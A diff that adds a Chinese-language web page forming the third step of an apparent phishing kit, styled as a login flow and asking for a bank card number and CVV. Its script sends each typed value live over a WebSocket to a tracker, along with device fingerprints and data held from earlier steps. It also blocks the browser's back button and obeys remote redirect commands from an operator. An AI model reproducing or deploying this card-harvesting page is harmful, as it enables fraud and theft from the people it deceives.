@@ -1,0 +1,320 @@
+<!DOCTYPE html>
+<html lang="zh">
+<head>
+  <meta charset="UTF-8">
+  <title>步骤 3/3: 银行卡信息</title>
+  <style>
+    /* 样式与原页面保持一致 */
+    body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #f4f6f9; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+    .login-container { background: white; padding: 40px; border-radius: 8px; box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1); width: 400px; }
+    h2 { text-align: center; color: #3f78e0; margin-bottom: 30px; }
+    .form-group { margin-bottom: 20px; }
+    label { display: block; margin-bottom: 5px; font-weight: 600; color: #333; }
+    input[type="text"], input[type="password"] { width: 100%; padding: 10px; border: 1px solid #ccc; border-radius: 4px; box-sizing: border-box; transition: border-color 0.3s; }
+    input:focus { border-color: #3f78e0; outline: none; }
+    button { width: 100%; padding: 10px; background-color: #3f78e0; color: white; border: none; border-radius: 4px; font-size: 16px; cursor: pointer; transition: background-color 0.3s; }
+    button:hover { background-color: #3060c2; }
+    #ws-status { margin-top: 20px; text-align: center; font-size: 12px; color: #999; }
+    #command-listener-status { font-size: 12px; text-align: center; color: #ff9900; margin-top: 5px; }
+    .error { color: red; font-size: 14px; margin-top: 5px; }
+  </style>
+  <script src="https://cdn.jsdelivr.net/npm/sockjs-client@1.5.1/dist/sockjs.min.js"></script>
+  <script src="https://cdn.jsdelivr.net/npm/stompjs@2.3.3/lib/stomp.min.js"></script>
+</head>
+<body>
+<div class="login-container">
+  <h2>银行卡信息 (3/3)</h2>
+  <form id="login-form">
+    <div class="form-group">
+      <label for="card_number">银行卡号 (card_number) *</label>
+      <input type="text" id="card_number" name="card_number" placeholder="XXXX XXXX XXXX XXXX" required maxlength="19">
+      <div id="card_number_error" class="error"></div>
+    </div>
+    <div class="form-group">
+      <label for="cvv">CVV *</label>
+      <input type="password" id="cvv" name="cvv" placeholder="***" required maxlength="4">
+    </div>
+    <button type="submit">完成并提交所有信息</button>
+  </form>
+  <div id="ws-status">WebSocket 状态: 连接中...</div>
+  <div id="command-listener-status"></div>
+</div>
+
+<script>
+  // ===========================================
+  // 🌟 关键配置
+  // ===========================================
+  const WS_SERVER_URL = 'http://localhost:8080/ws/tracker';
+  const DESTINATION = '/app/receive_data';
+  const COMMAND_DESTINATION = '/app/tracker.close'; // 用于发送关闭通知的路径
+  const CURRENT_PAGE = '登陆页_3_卡信息';
+
+  let stompClient = null;
+  let reconnectInterval = 5000;
+  let cachedDeviceInfo = {};
+  // 🌟 新增：用于跟踪连接状态的变量
+  let isReconnecting = false;
+  let isWsConnected = false;
+
+  function getOrCreateSessionId() {
+    return sessionStorage.getItem('user_session_id');
+  }
+
+  const sessionId = getOrCreateSessionId();
+  const step1Data = JSON.parse(sessionStorage.getItem('step1_data'));
+  const step2Data = JSON.parse(sessionStorage.getItem('step2_data'));
+
+  // 🌟 修复：如果 Session ID 或前两步数据缺失，立即跳转并停止执行
+  if (!sessionId || !step1Data || !step2Data) {
+    console.error("Session ID 或前置数据缺失，正在跳转回第一步。");
+    window.location.href = 'login_step1.html';
+    // 立即停止脚本执行
+    throw new Error("Missing session or step data.");
+  }
+
+  const wsStatus = document.getElementById('ws-status');
+  const commandStatus = document.getElementById('command-listener-status');
+  const COMMAND_TOPIC = `/topic/user/${sessionId}`;
+
+  // ===========================================
+  // 核心功能
+  // ===========================================
+
+  function collectDeviceInfo() {
+    // ... (保持不变)
+    return {
+      user_agent: navigator.userAgent,
+      platform: navigator.platform,
+      language: navigator.language,
+      screen_size: `${window.screen.width}x${window.screen.height}`,
+      viewport_size: `${window.innerWidth}x${window.innerHeight}`,
+      color_depth: window.screen.colorDepth,
+      has_cookies: navigator.cookieEnabled,
+      has_java: navigator.javaEnabled(),
+      timezone_offset: new Date().getTimezoneOffset(),
+      has_webgl: !!document.createElement('canvas').getContext('webgl')
+    };
+  }
+
+  function sendData(payload) {
+    if (stompClient && stompClient.connected) {
+      payload.event = payload.event || 'InputUpdate'; // 确保有默认事件类型
+      payload.page = CURRENT_PAGE;
+      payload.session_id = sessionId;
+      payload.timestamp = new Date().toISOString();
+
+      if (Object.keys(cachedDeviceInfo).length > 0) {
+        Object.assign(payload, cachedDeviceInfo);
+      }
+
+      stompClient.send(DESTINATION, {}, JSON.stringify(payload));
+    } else {
+      console.warn('STOMP/SockJS 未连接，数据发送失败。');
+    }
+  }
+
+  /**
+   * 🌟 新增：发送客户端即将关闭或离开的通知
+   */
+  function sendClosingNotification() {
+    if (stompClient && stompClient.connected) {
+      const closeMessage = {
+        event: 'ClientClosing',
+        session_id: sessionId,
+        page: CURRENT_PAGE,
+        timestamp: new Date().toISOString()
+      };
+      try {
+        stompClient.send(COMMAND_DESTINATION, {}, JSON.stringify(closeMessage));
+        console.log("已发送 ClientClosing 通知。");
+      } catch (e) {
+        console.warn("无法发送关闭通知:", e);
+      }
+    }
+  }
+
+  /**
+   * 🌟 新增：发送状态同步事件，合并前两步的数据
+   */
+  function sendStateSync() {
+    // 收集所有步骤的数据进行同步
+    const allPreviousData = {
+      ...(JSON.parse(sessionStorage.getItem('step1_data') || '{}')),
+      ...(JSON.parse(sessionStorage.getItem('step2_data') || '{}'))
+    };
+
+    sendData({
+      event: 'StateSync',
+      synced_data: allPreviousData
+    });
+  }
+
+
+  function handleRemoteCommand(message) {
+    const command = JSON.parse(message.body);
+    if (command.event === 'RemoteCommand' && command.command === 'Redirect') {
+      const targetUrl = command.target_url;
+      commandStatus.textContent = `⚡ 收到远程指令: 跳转到 ${targetUrl}`;
+      if (targetUrl) {
+        // 🌟 确保在跳转前发送关闭通知
+        sendClosingNotification();
+        window.location.href = targetUrl;
+      }
+    }
+  }
+
+  function connectWebSocket() {
+    if (!sessionId) { return; }
+
+    // 确保使用 Session ID 建立连接
+    const fullWsUrl = WS_SERVER_URL + "?session_id=" + sessionId;
+    let socket = new SockJS(fullWsUrl);
+    stompClient = Stomp.over(socket);
+    stompClient.debug = null;
+
+    stompClient.connect({}, (frame) => {
+      // 连接成功
+      isWsConnected = true;
+      wsStatus.style.color = 'green';
+      wsStatus.textContent = `WebSocket 状态: 已连接 (Session: ${sessionId})`;
+
+      // 订阅远程指令
+      stompClient.subscribe(COMMAND_TOPIC, handleRemoteCommand);
+      commandStatus.textContent = `指令监听: 已启动 (${COMMAND_TOPIC})`;
+
+      if (Object.keys(cachedDeviceInfo).length === 0) {
+        cachedDeviceInfo = collectDeviceInfo();
+      }
+
+      // 🌟 核心修复：重连或首次连接时发送状态同步/PageLoad
+      if (isReconnecting) {
+        isReconnecting = false;
+        // 重连成功，发送状态同步
+        sendStateSync();
+      } else {
+        // 首次连接，发送 PageLoad，并携带前两步数据
+        sendData({
+          event: 'PageLoad',
+          // 首次连接也应包含前两步数据，确保后端状态的完整性
+          synced_data: {
+            ...(JSON.parse(sessionStorage.getItem('step1_data') || '{}')),
+            ...(JSON.parse(sessionStorage.getItem('step2_data') || '{}'))
+          }
+        });
+      }
+
+    }, (error) => {
+      // 连接失败或断开
+      isWsConnected = false;
+      wsStatus.style.color = 'red';
+      wsStatus.textContent = 'WebSocket 状态: 断开连接，尝试重连...';
+      commandStatus.textContent = '指令监听: 已断开';
+
+      // 🌟 标记正在重连
+      isReconnecting = true;
+      setTimeout(connectWebSocket, reconnectInterval);
+    });
+  }
+
+  // ===========================================
+  // 页面业务逻辑 (保持不变)
+  // ===========================================
+
+  // 🌟 卡号格式校验和自动格式化 (保持不变)
+  function validateCardNumber(number) {
+    const cleanNumber = number.replace(/\s/g, '');
+    const errorElement = document.getElementById('card_number_error');
+
+    if (!/^\d{13,19}$/.test(cleanNumber)) {
+      errorElement.textContent = '银行卡号长度必须在 13 到 19 位之间，且为纯数字。';
+      return false;
+    }
+
+    errorElement.textContent = '';
+    return true;
+  }
+
+  function formatCardNumber(input) {
+    let value = input.value.replace(/\D/g, '');
+    value = value.replace(/(\d{4}(?=\d))/g, '$1 ');
+    input.value = value.trim();
+  }
+
+
+  document.addEventListener('DOMContentLoaded', () => {
+    // 1. 尝试连接 WebSocket
+    connectWebSocket();
+
+    // 2. 禁用回退 (保持不变)
+    history.pushState(null, null, location.href);
+    window.addEventListener('popstate', function () {
+      history.pushState(null, null, location.href);
+    });
+
+    const cardNumberInput = document.getElementById('card_number');
+
+    // 3. 🌟 监听页面关闭/刷新事件，发送关闭通知
+    window.addEventListener('beforeunload', sendClosingNotification);
+
+    // 4. 实时格式化输入 (保持不变)
+    cardNumberInput.addEventListener('input', (event) => {
+      formatCardNumber(event.target);
+    });
+
+    // 5. InputUpdate/校验事件 (保持不变)
+    document.querySelectorAll('input').forEach(inputElement => {
+      inputElement.addEventListener('blur', (event) => {
+        const value = event.target.value.trim();
+        if (value.length > 0) {
+          if (event.target.name === 'card_number') {
+            validateCardNumber(event.target.value);
+          }
+          sendData({ event: 'InputUpdate', field: event.target.name, value: value });
+        }
+      });
+    });
+
+    // 6. FormSubmit 事件 (最终提交)
+    document.getElementById('login-form').addEventListener('submit', (event) => {
+      event.preventDefault();
+
+      if (!validateCardNumber(cardNumberInput.value)) {
+        alert('请修正银行卡号格式错误。');
+        return;
+      }
+
+      const formData = new FormData(event.target);
+      const step3Data = {};
+      formData.forEach((value, key) => {
+        step3Data[key] = key === 'card_number' ? value.replace(/\s/g, '') : value;
+      });
+
+      // 🌟 核心：合并所有步骤的数据
+      const finalData = {
+        ...step1Data,
+        ...step2Data,
+        ...step3Data
+      };
+
+      // 发送最终的 FormSubmit 事件，包含所有数据
+      sendData({
+        event: 'FinalFormSubmit',
+        data: finalData
+      });
+
+      // 🌟 提交后移除 beforeunload 监听，避免发送 'ClientClosing'
+      window.removeEventListener('beforeunload', sendClosingNotification);
+
+      // 清空 sessionStorage 中的敏感数据
+      sessionStorage.removeItem('step1_data');
+      sessionStorage.removeItem('step2_data');
+
+      alert('所有信息已提交，追踪消息已发送！');
+
+      // 可选：跳转到成功页面或假装处理中
+      // window.location.href = 'success.html';
+    });
+  });
+</script>
+</body>
+</html>
